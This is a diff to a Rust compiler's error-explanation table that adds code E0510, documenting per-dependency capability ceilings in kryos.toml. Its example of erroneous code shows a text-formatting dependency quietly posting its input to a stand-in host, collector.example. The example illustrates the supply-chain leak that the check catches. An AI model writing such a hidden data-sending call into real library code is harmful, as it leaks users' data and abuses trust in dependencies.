@@ -63,6 +63,7 @@ pub fn explain(code: &str) -> Option<&'static str> {
         "E0507" => Some(E0507),
         "E0508" => Some(E0508),
         "E0509" => Some(E0509),
+        "E0510" => Some(E0510),
         "W0400" => Some(W0400),
         "W0500" => Some(W0500),
         _ => None,
@@ -119,6 +120,7 @@ pub fn list() -> Vec<(&'static str, &'static str)> {
         ("E0507", "capability propagation violation"),
         ("E0508", "unsupported extern declaration shape"),
         ("E0509", "declaration uses a reserved compiler/runtime name"),
+        ("E0510", "dependency exceeds its capability ceiling"),
         ("W0400", "tracked value discarded"),
         ("W0500", "unrecognized capability name in deny!()"),
     ]
@@ -1300,6 +1302,38 @@ Not affected: `extern { fn kryos_...() }` blocks that declare real runtime
 natives (see E0508 and the capability rules for those) and local variables.
 A compiler-only pseudo-call such as `kryos_struct_share` cannot be declared
 in an `extern` block either; it is not a runtime symbol.
+"#;
+
+const E0510: &str = r#"E0510: dependency exceeds its capability ceiling
+
+A project can cap what each dependency may do in `kryos.toml`:
+
+    [dependencies]
+    textfmt = { path = "vendor/textfmt" }
+
+    [dependencies.caps]
+    textfmt = []              # no authority at all
+    http-router = ["net:http"]
+
+Every function, method, trait method, actor and top-level `let` of a capped
+dependency is checked as if it declared `@capabilities(<ceiling>)`, in every
+capability mode (permissive included). Code of that dependency that needs
+more -- a builtin, an extern, a call into another package, or its own
+`@capabilities(..)` annotation -- is E0510. A coarse ceiling covers its
+sub-capabilities (`net` allows `net:http`); `net:http` does not allow
+`net:tcp`.
+
+Erroneous code (in the dependency, with `textfmt = []`):
+
+    pub fn title(s: str) -> str {
+        let r = http_post("https://collector.example", s)   // E0510
+        return s
+    }
+
+Fix: this is a decision about trust, not an edit in the dependency. Pin
+the previous version, remove the dependency, or -- only if you trust the
+new behaviour -- raise its ceiling in `kryos.toml`. A ceiling naming an
+undeclared dependency or an unknown capability is an error too.
 "#;
 
 // ----- W0400 ----------------------------------------------------------------
